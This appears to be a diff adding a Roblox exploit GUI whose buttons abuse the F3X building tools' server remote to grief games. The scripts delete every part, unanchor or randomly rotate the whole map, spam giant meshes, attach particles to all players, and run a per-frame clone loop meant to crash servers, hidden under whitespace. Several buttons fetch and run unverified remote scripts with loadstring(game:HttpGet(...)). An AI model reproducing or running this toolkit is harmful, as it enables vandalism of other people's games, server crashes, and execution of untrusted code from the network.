+			CreatePart(CFrame.new(math.floor(e),math.floor(f),math.floor(g)) + Vector3.new(0,6,0), workspace)
+	
+			task.wait(0.1) -- Small wait to let the part spawn
+	
+			-- Loop through workspace to find the part we just created
+			for i,v in pairs(workspace:GetDescendants()) do
+				if v:IsA("BasePart") and v.CFrame.x == math.floor(e) and v.CFrame.z == math.floor(g) then
+					SetName(v, "Sky")
+					AddMesh(v)
+					SetMesh(v, "8006679977") -- The Sphere Mesh ID
+					SetTexture(v, id) -- Your Skybox Texture ID
+					MeshResize(v, Vector3.new(50,50,50)) -- Size of the skybox
+					SetLocked(v, true)
+				end
+			end
+		end
+	
+		-- ==========================================
+		-- RUN THE FUNCTION
+		-- ==========================================
+		-- This is the ID from your script. 
+		-- Change "74695241693105" to whatever skybox image ID you want.
+		Sky("74695241693105") 
+	
+	end)
+end;
+task.spawn(C_19);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_1c()
+local script = G2L["1c"];
+	script.Parent.MouseButton1Click:Connect(function()
+	
+	local textbox = script.Parent.Parent.TextBox
+	
+	--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+	local player = game.Players.LocalPlayer
+	local char = player.Character
+	local tool
+	for i,v in player:GetDescendants() do
+		if v.Name == "SyncAPI" then
+			tool = v.Parent
+		end
+	end
+	for i,v in game.ReplicatedStorage:GetDescendants() do
+		if v.Name == "SyncAPI" then
+			tool = v.Parent
+		end
+	end
+	remote = tool.SyncAPI.ServerEndpoint
+	function _(args)
+		remote:InvokeServer(unpack(args))
+	end
+	function SetCollision(part,boolean)
+		local args = {
+			[1] = "SyncCollision",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["CanCollide"] = boolean
+				}
+			}
+		}
+		_(args)
+	end
+	function SetAnchor(boolean,part)
+		local args = {
+			[1] = "SyncAnchor",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["Anchored"] = boolean
+				}
+			}
+		}
+		_(args)
+	end
+	function CreatePart(cf,parent)
+		local args = {
+			[1] = "CreatePart",
+			[2] = "Normal",
+			[3] = cf,
+			[4] = parent
+		}
+		_(args)
+	end
+	function DestroyPart(part)
+		local args = {
+			[1] = "Remove",
+			[2] = {
+				[1] = part
+			}
+		}
+		_(args)
+	end
+	function MovePart(part,cf)
+		local args = {
+			[1] = "SyncMove",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["CFrame"] = cf
+				}
+			}
+		}
+		_(args)
+	end
+	function Resize(part,size,cf)
+		local args = {
+			[1] = "SyncResize",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["CFrame"] = cf,
+					["Size"] = size
+				}
+			}
+		}
+		_(args)
+	end
+	function AddMesh(part)
+		local args = {
+			[1] = "CreateMeshes",
+			[2] = {
+				[1] = {
+					["Part"] = part
+				}
+			}
+		}
+		_(args)
+	end
+	
+	function SetMesh(part,meshid)
+		local args = {
+			[1] = "SyncMesh",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["MeshId"] = "rbxassetid://"..meshid
+				}
+			}
+		}
+		_(args)
+	end
+	function SetTexture(part, texid)
+		local args = {
+			[1] = "SyncMesh",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["TextureId"] = "rbxassetid://"..texid
+				}
+			}
+		}
+		_(args)
+	end
+	function SetName(part, stringg)
+		local args = {
+			[1] = "SetName",
+			[2] = {
+				[1] = part
+			},
+			[3] = stringg
+		}
+	
+		_(args)
+	end
+	function MeshResize(part,size)
+		local args = {
+			[1] = "SyncMesh",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["Scale"] = size
+				}
+			}
+		}
+		_(args)
+	end
+	function Weld(part1, part2,lead)
+		local args = {
+			[1] = "CreateWelds",
+			[2] = {
+				[1] = part1,
+				[2] = part2
+			},
+			[3] = lead
+		}
+		_(args)
+	
+	end
+	function SetLocked(part,boolean)
+		local args = {
+			[1] = "SetLocked",
+			[2] = {
+				[1] = part
+			},
+			[3] = boolean
+		}
+		_(args)
+	end
+	function SetTrans(part,int)
+		local args = {
+			[1] = "SyncMaterial",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["Transparency"] = int
+				}
+			}
+		}
+		_(args)
+	end
+	function CreateSpotlight(part)
+		local args = {
+			[1] = "CreateLights",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["LightType"] = "SpotLight"
+				}
+			}
+		}
+		_(args)
+	end
+	function SyncLighting(part,brightness)
+		local args = {
+			[1] = "SyncLighting",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["LightType"] = "SpotLight",
+					["Brightness"] = brightness
+				}
+			}
+		}
+		_(args)
+	end
+	function Color(part,color)
+		local args = {
+			[1] = "SyncColor",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["Color"] = color,
+					["UnionColoring"] = false
+				}
+			}
+		}
+		_(args)
+	end
+	function SpawnDecal(part,side)
+		local args = {
+			[1] = "CreateTextures",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["Face"] = side,
+					["TextureType"] = "Decal"
+				}
+			}
+		}
+	
+		_(args)
+	end
+	function AddDecal(part,asset,side)
+		local args = {
+			[1] = "SyncTexture",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["Face"] = side,
+					["TextureType"] = "Decal",
+					["Texture"] = "rbxassetid://".. asset
+				}
+			}
+		}
+		_(args)
+	end
+	
+	function Sky(id)
+		local e = char.HumanoidRootPart.CFrame.x
+		local f = char.HumanoidRootPart.CFrame.y
+		local g = char.HumanoidRootPart.CFrame.z
+		local spawnPos = CFrame.new(math.floor(e), math.floor(f), math.floor(g)) + Vector3.new(0, 6, 0)
+	
+		CreatePart(spawnPos, workspace)
+		task.wait(0.2) 
+	
+		local skyPart
+		for i, v in workspace:GetDescendants() do
+			if v:IsA("BasePart") and (v.Position - spawnPos.p).Magnitude < 1 then
+				skyPart = v
+				SetName(v, "RandomSpinSky")
+				AddMesh(v)
+				SetMesh(v, "111891702759441")
+				SetTexture(v, id)
+				MeshResize(v, Vector3.new(2500, 2500, 2500))
+				SetLocked(v, true)
+				SetAnchor(true, v)
+				SetCollision(v, false)
+				break
+			end
+		end
+	
+		if skyPart then
+			local t = 0
+			local baseSpeed = 19
+			local randomness = 19
+	
+			game:GetService("RunService").Heartbeat:Connect(function(dt)
+				t = t + dt
+	
+				local rotX = math.sin(t * 1.5) * randomness
+				local rotY = t * baseSpeed 
+				local rotZ = math.cos(t * 2.1) * randomness
+	
+				local newCf = spawnPos * CFrame.Angles(
+					math.rad(rotX), 
+					math.rad(rotY), 
+					math.rad(rotZ)
+				)
+	
+				MovePart(skyPart, newCf)
+			end)
+		end
+	end
+	
+		Sky(textbox)
+		
+	end)
+end;
+task.spawn(C_1c);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_1f()
+local script = G2L["1f"];
+	script.Parent.MouseButton1Click:Connect(function()
+	
+	local textbox = script.Parent.Parent.TextBox
+	
+	-- NOT BY ME
+	
+	local Player = game.Players.LocalPlayer
+	local text = script.Parent.Parent.TextBox
+	
+	local function GetF3XRemote()  
+		for _, v in pairs(game:GetDescendants()) do  
+			if v.Name == "SyncAPI" then 
+				return v:FindFirstChild("ServerEndpoint") or v 
+			end  
+		end  
+	end  
+	
+	local function F3X_Invoke(...)  
+		local remote = GetF3XRemote()  
+		if remote then 
+			remote:InvokeServer(...) 
+		end  
+	end  
+	
+	print("Fixed Script: Anti-Gravity Mode Activated")
+	
+	task.spawn(function()  
+		while true do  
+			local char = Player.Character  
+			if char and char:FindFirstChild("Head") then  
+				-- Vị trí xuất phát (Trên đầu 4 studs)
+				local headPos = char.Head.Position
+				local spawnPos = headPos + Vector3.new(0, 4, 0) 
+				local currentCF = CFrame.new(spawnPos) 
+	
+				-- 1. Tạo Part (Giữ nguyên tư thế đứng thẳng)
+				F3X_Invoke("CreatePart", "Normal", currentCF, workspace)  
+	
+				task.spawn(function()  
+					task.wait(0.1) -- Đợi server tạo Part xong
+	
+					for _, p in pairs(workspace:GetChildren()) do  
+						if p:IsA("BasePart") and (p.Position - spawnPos).Magnitude < 2 then  
+	
+							-- 2. Thiết lập hiển thị (Size 10x10, Tàng hình khối gạch)
+							F3X_Invoke("SyncMaterial", {{["Part"] = p, ["Transparency"] = 1}})
+							F3X_Invoke("SyncCanCollide", {{["Part"] = p, ["CanCollide"] = false}})
+							F3X_Invoke("SyncResize", {{["Part"] = p, ["CFrame"] = currentCF, ["Size"] = Vector3.new(10, 10, 0.1)}})  
+	
+							-- 3. Dán Texture ID mới của bạn
+							local faces = {Enum.NormalId.Front, Enum.NormalId.Back}  
+							for _, face in pairs(faces) do  
+								F3X_Invoke("CreateTextures", {{["Part"] = p, ["Face"] = face, ["TextureType"] = "Decal"}})  
+								F3X_Invoke("SyncTexture", {{["Part"] = p, ["Face"] = face, ["TextureType"] = "Decal", ["Texture"] = text}})  
+							end  
+	
+							-- 4. BAY LÊN (Sửa lỗi rơi: Giữ Anchored và dùng SyncMove thông minh)
+							-- Chúng ta dùng 15 bước, mỗi bước bay lên 2 studs để vừa mượt vừa không lag
+							for i = 1, 15 do
+								if p and p.Parent then
+									currentCF = currentCF * CFrame.new(0, 2, 0) -- Mỗi lần nhích lên 2 studs
+									F3X_Invoke("SyncMove", {{["Part"] = p, ["CFrame"] = currentCF}})
+									task.wait(0.2) -- Đợi 0.2s mỗi bước để tạo hiệu ứng trôi chậm
+								end
+							end
+	
+							-- 5. Xóa Part sau khi bay xong
+							F3X_Invoke("Remove", {p})  
+							break 
+						end  
+					end  
+				end)  
+			end  
+			task.wait(2.5) -- Tốc độ tạo hạt mới (Giảm spam để tránh lag tối đa)
+		end  
+	end)
+		
+	end)
+	
+end;
+task.spawn(C_1f);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_22()
+local script = G2L["22"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--NOT BY ME
+		local text = script.Parent.TextBox.Text
+		
+		local Players = game:GetService("Players")
+		local LocalPlayer = Players.LocalPlayer
+	
+		local PARTICLE_HEAD = text
+		local PARTICLE_TORSO = text
+		local PARTICLE_ARM = text
+	
+		local function getF3XRemote()
+			local tool
+			if LocalPlayer.Character then
+				tool = LocalPlayer.Character:FindFirstChild("Building Tools+")
+			end
+			if not tool and LocalPlayer:FindFirstChild("Backpack") then
+				tool = LocalPlayer.Backpack:FindFirstChild("Building Tools+")
+			end
+			if not tool then
+				for _, v in ipairs(LocalPlayer:GetDescendants()) do
+					if v.Name == "SyncAPI" then tool = v.Parent break end
+				end
+			end
+			if not tool then
+				for _, v in ipairs(game.ReplicatedStorage:GetDescendants()) do
+					if v.Name == "SyncAPI" then tool = v.Parent break end
+				end
+			end
+			if tool then
+				return tool:FindFirstChild("SyncAPI") and tool.SyncAPI:FindFirstChild("ServerEndpoint")
+			end
+			return nil
+		end
+	
+		local remote = getF3XRemote()
+		if not remote then return end
+	
+		local function _(args) pcall(function() remote:InvokeServer(unpack(args)) end) end
+		local function SpawnParticle(part) _({"CreateDecorations", {{["Part"] = part, ["DecorationType"] = "ParticleEmitter"}}}) end
+	
+		local function SyncParticle(part, tex) 
+			_({"SyncDecorate", {{
+				["Part"] = part,
+				["DecorationType"] = "ParticleEmitter",
+				["Texture"] = "rbxassetid://" .. tex,
+				["Size"] = "1", 
+				["Speed"] = 5,
+				["Rate"] = 50,
+				["Lifetime"] = 999999,
+				["SpreadAngle"] = 50,
+				["LightEmission"] = 1,
+				["LightInfluence"] = 0
+			}}}) 
+		end
+	
+		local function removeExisting(part)
+			for _, v in ipairs(part:GetChildren()) do
+				if v:IsA("ParticleEmitter") then
+					v:Destroy()
+				end
+			end
+		end
+	
+		local processed = {}
+	
+		local function applyParticles(plr)
+			if not plr.Character then return end
+			if processed[plr] then return end
+	
+			local char = plr.Character
+			local head = char:FindFirstChild("Head")
+			local torso = char:FindFirstChild("Torso") or char:FindFirstChild("UpperTorso")
+			local leftArm = char:FindFirstChild("Left Arm") or char:FindFirstChild("LeftUpperArm")
+			local rightArm = char:FindFirstChild("Right Arm") or char:FindFirstChild("RightUpperArm")
+	
+			processed[plr] = true
+	
+			if head then
+				task.spawn(function()
+					removeExisting(head)
+					SpawnParticle(head)
+					task.wait(0.05)
+					SyncParticle(head, PARTICLE_HEAD)
+				end)
+			end
+	
+			if torso then
+				task.spawn(function()
+					removeExisting(torso)
+					SpawnParticle(torso)
+					task.wait(0.05)
+					SyncParticle(torso, PARTICLE_TORSO)
+				end)
+			end
+	
+			if leftArm then
+				task.spawn(function()
+					removeExisting(leftArm)
+					SpawnParticle(leftArm)
+					task.wait(0.05)
+					SyncParticle(leftArm, PARTICLE_ARM)
+				end)
+			end
+	
+			if rightArm then
+				task.spawn(function()
+					removeExisting(rightArm)
+					SpawnParticle(rightArm)
+					task.wait(0.05)
+					SyncParticle(rightArm, PARTICLE_ARM)
+				end)
+			end
+		end
+	
+		local function handlePlayer(plr)
+			applyParticles(plr)
+	
+			plr.CharacterAdded:Connect(function()
+				processed[plr] = nil
+				task.wait(1)
+				applyParticles(plr)
+			end)
+		end
+	
+		for _, plr in ipairs(Players:GetPlayers()) do
+			handlePlayer(plr)
+		end
+	
+		Players.PlayerAdded:Connect(handlePlayer)
+	
+		Players.PlayerRemoving:Connect(function(plr)
+			processed[plr] = nil
+		end)
+	end)
+end;
+task.spawn(C_22);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_25()
+local script = G2L["25"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--NOT BY ME
+		script.Parent.MouseButton1Click:Connect(function()
+			local player = game.Players.LocalPlayer
+			local char = player.Character
+			local tool
+	
+			for _,v in ipairs(player:GetDescendants()) do
+				if v.Name == "SyncAPI" then
+					tool = v.Parent
+				end
+			end
+	
+			for _,v in ipairs(game.ReplicatedStorage:GetDescendants()) do
+				if v.Name == "SyncAPI" then
+					tool = v.Parent
+				end
+			end
+	
+			if not tool then return end
+	
+			local remote = tool.SyncAPI.ServerEndpoint
+			local function _(args)
+				remote:InvokeServer(unpack(args))
+			end
+	
+			function SetRotation(part, rotation)
+				local args = {
+					[1] = "SyncRotate",
+					[2] = {
+						[1] = {
+							["Part"] = part,
+							["CFrame"] = CFrame.new(part.Position) * CFrame.Angles(
+								math.rad(rotation.X),
+								math.rad(rotation.Y),
+								math.rad(rotation.Z)
+							)
+						}
+					}
+				}
+				_(args)
+			end
+	
+			function RandomRotate()
+				for _,v in ipairs(workspace:GetDescendants()) do
+					if v:IsA("BasePart") then
+	
+						local skip = false
+	
+	
+						if v:FindFirstAncestorOfClass("Model") then
+							local model = v:FindFirstAncestorOfClass("Model")
+							if game.Players:GetPlayerFromCharacter(model) then
+								skip = true
+							end
+						end
+	
+	
+						if v.Name == "Sky" then
+							skip = true
+						end
+	
+	
+						local mesh = v:FindFirstChildOfClass("SpecialMesh")
+						if mesh and tostring(mesh.MeshId):find("111891702759441") then
+							skip = true
+						end
+	
+						if v:IsA("MeshPart") and tostring(v.MeshId):find("111891702759441") then
+							skip = true
+						end
+	
+						if not skip then
+							task.spawn(function()
+								local randomRotation = Vector3.new(
+									math.random(0,360),
+									math.random(0,360),
+									math.random(0,360)
+								)
+								SetRotation(v, randomRotation)
+							end)
+						end
+					end
+				end
+			end
+	
+			RandomRotate()
+	
+	
+		end)
+	end)
+end;
+task.spawn(C_25);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_28()
+local script = G2L["28"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--NOT BY ME
+	
+	local player = game.Players.LocalPlayer
+	local char = player.Character
+	local tool
+	
+	for _,v in ipairs(player:GetDescendants()) do
+		if v.Name == "SyncAPI" then
+			tool = v.Parent
+		end
+	end
+	for _,v in ipairs(game.ReplicatedStorage:GetDescendants()) do
+		if v.Name == "SyncAPI" then
+			tool = v.Parent
+		end
+	end
+	
+	if not tool then return end
+	
+	local remote = tool.SyncAPI.ServerEndpoint
+	local function _(args)
+		remote:InvokeServer(unpack(args))
+	end
+	
+	function SetAnchor(boolean,part)
+		local args = {
+			[1] = "SyncAnchor",
+			[2] = {
+				[1] = {
+					["Part"] = part,
+					["Anchored"] = boolean
+				}
+			}
+		}
+		_(args)
+	end
+	
+	function SetLocked(part,boolean)
+		local args = {
+			[1] = "SetLocked",
+			[2] = {
+				[1] = part
+			},
+			[3] = boolean
+		}
+		_(args)
+	end
+	
+	function Unanchor()
+		for _,v in ipairs(workspace:GetDescendants()) do
+			if v:IsA("BasePart") then
+				local skip = false
+	
+				if v.Name == "Sky" then
+					skip = true
+				end
+	
+				local mesh = v:FindFirstChildOfClass("SpecialMesh")
+				if mesh and tostring(mesh.MeshId):find("111891702759441") then
+					skip = true
+				end
+	
+				if v:IsA("MeshPart") and tostring(v.MeshId):find("111891702759441") then
+					skip = true
+				end
+	
+				if not skip then
+					task.spawn(function()
+						SetLocked(v,true)
+						SetAnchor(false,v)
+					end)
+				end
+			end
+		end
+	end
+	
+	Unanchor()
+	
+	end)
+end;
+task.spawn(C_28);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_2e()
+local script = G2L["2e"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/xbyq/r04dbl0cking/refs/heads/main/r04dbl0cking.lua"))()
+	end)
+end;
+task.spawn(C_2e);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_30()
+local script = G2L["30"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+		loadstring(game:HttpGet("https://pastebin.com/raw/d914ibQG"))()
+	end)
+end;
+task.spawn(C_30);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_32()
+local script = G2L["32"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local Players = game:GetService("Players")
+		local Rst = game:GetService("ReplicatedStorage")
+		local player = Players.LocalPlayer
+	
+		local tool
+	
+		for _, v in ipairs(player:GetDescendants()) do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+			end
+		end
+	
+		for _, v in ipairs(Rst:GetDescendants()) do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+			end
+		end
+	
+		if not tool or not tool:FindFirstChild("SyncAPI") then
+			warn("F3X SyncAPI not found")
+			return
+		end
+	
+		local remote = tool.SyncAPI:FindFirstChild("ServerEndpoint")
+	
+		if not remote then
+			warn("F3X ServerEndpoint not found")
+			return
+		end
+	
+		local function invoke(args)
+			return remote:InvokeServer(unpack(args))
+		end
+	
+		local function createTrollface(position)
+			local cf = CFrame.new(position)
+	
+			invoke({"CreatePart", "Normal", cf, workspace})
+	
+			task.wait(0.2)
+	
+			local part
+	
+			for _, v in ipairs(workspace:GetDescendants()) do
+				if v:IsA("BasePart")
+					and v.Name == "Part"
+					and (v.Position - position).Magnitude < 2 then
+					part = v
+					break
+				end
+			end
+	
+			if not part then return end
+	
+			invoke({"CreateMeshes", {{Part = part}}})
+	
+			invoke({"SyncResize", {{
+				Part = part,
+				CFrame = cf,
+				Size = Vector3.new(100, 100, 100)
+			}}})
+	
+			invoke({"SyncMesh", {{
+				Part = part,
+				MeshId = "rbxassetid://64445837"
+			}}})
+	
+			invoke({"SyncMesh", {{
+				Part = part,
+				TextureId = "rbxassetid://64445853"
+			}}})
+	
+			invoke({"SyncMesh", {{
+				Part = part,
+				Scale = Vector3.new(100, 100, 100)
+			}}})
+	
+			invoke({"SyncCollision", {{
+				Part = part,
+				CanCollide = false
+			}}})
+	
+			invoke({"SyncAnchor", {{
+				Part = part,
+				Anchored = false
+			}}})
+		end
+	
+		while true do
+			task.wait(0.3)
+	
+			local character = player.Character
+			local root = character and character:FindFirstChild("HumanoidRootPart")
+	
+			if root then
+				local position = root.Position + Vector3.new(
+					math.random(-600, 600),
+					math.random(600, 1000),
+					math.random(-600, 600)
+				)
+	
+				task.spawn(createTrollface, position)
+			end
+		end
+	end)
+end;
+task.spawn(C_32);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_34()
+local script = G2L["34"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+		loadstring(game:HttpGet("https://scriptblox.com/raw/Universal-Script-C00LGUI-REVIVAL-BY-HYPERION-30031"))()
+	end)
+end;
+task.spawn(C_34);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_36()
+local script = G2L["36"];
+	script.Parent.MouseButton1Click:Connect(function()
+		loadstring(game:HttpGet("https://pastefy.app/trOtfEYt/raw"))()
+	end)
+end;
+task.spawn(C_36);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_38()
+local script = G2L["38"];
+	script.Parent.MouseButton1Click:Connect(function()
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source"))()
+	end)
+end;
+task.spawn(C_38);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_3a()
+local script = G2L["3a"];
+	script.Parent.MouseButton1Click:Connect(function()
+		loadstring(game:HttpGet("https://scriptblox.com/raw/F3X-Building-Tools-F3x-Polaria-226596"))()
+	end)
+end;
+task.spawn(C_3a);
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+local function C_3c()
+local script = G2L["3c"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+		loadstring(game:HttpGet("https://scriptblox.com/raw/Universal-Script-f3x-gui-collection-230930"))()
+	end)
+end;
+task.spawn(C_3c);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_3f()
+local script = G2L["3f"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--NOT BY ME
+		--copy n pasted from 1sw0rd1's model to f3x, credits to him!
+		local Players = game:GetService("Players")
+		local player = Players.LocalPlayer
+	
+		local character = player.Character 
+	
+		local player = game.Players.LocalPlayer
+		local char = player.Character
+	
+		local backpack = player.Backpack
+	
+		local function getf3x()
+			for _, v in ipairs(backpack:GetChildren()) do
+				if v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+			for _, v in ipairs(char:GetChildren()) do
+				if v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+	
+			return nil
+		end
+	
+		-- get all info
+	
+		local f3x = getf3x()
+		if not f3x then
+			warn("you dont have f3x skid")
+		end
+		local syncapi = f3x.SyncAPI
+		local serverendpoint = syncapi.ServerEndpoint
+	
+		local function delete(part)
+			local args = {
+				[1] = "Remove",
+				[2] = {
+					[1] = part
+				}
+			}
+			serverendpoint:InvokeServer(unpack(args))
+		end
+	
+		local function deleteall()
+			for _, v in ipairs(workspace:GetDescendants()) do
+				if (v:IsA("BasePart") or v:IsA("UnionOperation")) and v.Name ~= "Sky" then
+					spawn(function()
+						delete(v)
+					end)
+				end
+			end
+		end
+	
+		deleteall()
+	
+	end)
+end;
+task.spawn(C_3f);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_42()
+local script = G2L["42"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--NOT BY ME
+	
+		local player = game.Players.LocalPlayer
+		local char = player.Character
+		local tool
+	
+		for _,v in ipairs(player:GetDescendants()) do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+			end
+		end
+		for _,v in ipairs(game.ReplicatedStorage:GetDescendants()) do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+			end
+		end
+	
+		if not tool then return end
+	
+		local remote = tool.SyncAPI.ServerEndpoint
+		local function _(args)
+			remote:InvokeServer(unpack(args))
+		end
+	
+		function SetAnchor(boolean,part)
+			local args = {
+				[1] = "SyncAnchor",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["Anchored"] = boolean
+					}
+				}
+			}
+			_(args)
+		end
+	
+		function SetLocked(part,boolean)
+			local args = {
+				[1] = "SetLocked",
+				[2] = {
+					[1] = part
+				},
+				[3] = boolean
+			}
+			_(args)
+		end
+	
+		function Unanchor()
+			for _,v in ipairs(workspace:GetDescendants()) do
+				if v:IsA("BasePart") then
+					local skip = false
+	
+					if v.Name == "Sky" then
+						skip = true
+					end
+	
+					local mesh = v:FindFirstChildOfClass("SpecialMesh")
+					if mesh and tostring(mesh.MeshId):find("111891702759441") then
+						skip = true
+					end
+	
+					if v:IsA("MeshPart") and tostring(v.MeshId):find("111891702759441") then
+						skip = true
+					end
+	
+					if not skip then
+						task.spawn(function()
+							SetLocked(v,true)
+							SetAnchor(true,v)
+						end)
+					end
+				end
+			end
+		end
+	
+		Unanchor()
+	
+	end)
+end;
+task.spawn(C_42);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_45()
+local script = G2L["45"];
+	script.Parent.MouseButton1Click:Connect(function()
+		--█   █  ███  ████  █   █ ███ █   █  ███       ████  ████  ███ █   █  ███  █████ █████     ████  ███  ████  ███ ████  █████     ███  █   █ █████  ███  ████  █   
+		--█░  █░█ ░░█ █░░░█ ██  █░ █░░██  █░█ ░░░ █    █░░░█ █░░░█  █░░█░  █░█ ░░█  ░█░░░█░░░░░   █ ░░░░█ ░░░ █░░░█  █░░█░░░█  ░█░░░   █ ░░█ █░  █░█░░░░░█ ░░█ █░░░█ █░  
+		--█░█ █░█████░████░░█░█ █░░█░░█░█ █░█░ ██░ ░   ████░░████░░ █░░█░░ █░█████░  █░░░████░░░   ███░░█░ ░░░████░░ █░░████░░  █░░░░  █████░█████░████░░█████░█░░░█░█░░ 
+		--██░██░█░░░█░█░░█░ █░░██░░█░░█░░██░█░░ █░█ ░  █░░░░ █░░█░ ░█░░ █░█ ░█░░░█░░ █░░ █░░░░      ░░█ █░░   █░░█░ ░█░░█░░░░ ░ █░░    █░░░█░█░░░█░█░░░░ █░░░█░█░░ █░░░░ 
+		--█░░ █░█░░░█░█░░░█░█░░ █░███░█░░ █░░███ ░░░   █░░░░░█░░░█░███░  █ ░ █░░░█░░ █░░ █████░   ████░░ ███  █░░░█░███░█░░░░░  █░░    █░░░█░█░░░█░█████░█░░░█░████ ░█ ░ 
+		--░░░ ░░░░  ░░░░  ░ ░░  ░░░░░ ░░  ░░ ░░░ ░ ░   ░░    ░░  ░ ░░░   ░ ░ ░░  ░░  ░░  ░░░░░    ░░░░ ░ ░░░  ░░  ░ ░░░ ░░      ░░     ░░  ░░░░  ░░░░░░░ ░░  ░░░░░░ ░░  
+		--░   ░ ░   ░ ░   ░ ░   ░ ░░░ ░   ░  ░░░       ░     ░   ░ ░░░   ░   ░   ░   ░   ░░░░░    ░░░░   ░░░  ░   ░ ░░░ ░       ░      ░   ░ ░   ░ ░░░░░ ░   ░ ░░░░  ░ 
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	 --NOT BY ME BTW
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
+		--i putted alldis just for you dont show this for accident <3
+		--made by pickelover, credits to him!!
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+	
+		local Players = game:GetService("Players")
+		local workspace = game:GetService("Workspace")
+		local player = Players.LocalPlayer
+	
+		local function findTool()
+			local char = player.Character or player.CharacterAdded:Wait()
+	
+			for _, v in ipairs(char:GetChildren()) do
+				if v:IsA("Tool") and v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+	
+			for _, v in ipairs(player.Backpack:GetChildren()) do
+				if v:IsA("Tool") and v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+		end
+	
+		local tool = findTool()
+		if not tool then return end
+	
+		local remote = tool.SyncAPI.ServerEndpoint
+		local function call(a)
+			return remote:InvokeServer(unpack(a))
+		end
+	
+		for _, stupidguy in ipairs(workspace:GetDescendants()) do
+	
+	
+			task.spawn(function()
+				call({ "CreateMeshes", { { Part = stupidguy } } })
+			end)
+	
+			task.spawn(function()
+				call({
+					"SyncMesh",
+					{{
+						Part = stupidguy,
+						MeshId = "rbxassetid://12902786354",
+					}}
+				})
+			end)
+			game:GetService("RunService").Heartbeat:Connect(function()
+				local clonething = {
+					[1] = "Clone",
+					[2] = {
+						[1] = stupidguy
+					},
+					[3] = game.Workspace
+				}
+	
+				remote:InvokeServer(unpack(clonething))
+	
+			end)
+		end
+	end)
+end;
+task.spawn(C_45);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_48()
+local script = G2L["48"];
+	local button = script.Parent
+	
+	button.Activated:Connect(function()
+		--not by me
+		local player = game.Players.LocalPlayer
+		local char = player.Character
+		local backpack = player.Backpack
+	
+		local function getf3x()
+			for _, v in ipairs(backpack:GetChildren()) do
+				if v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+			for _, v in ipairs(char:GetChildren()) do
+				if v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+			return nil
+		end
+	
+		local f3x = getf3x()
+		if not f3x then
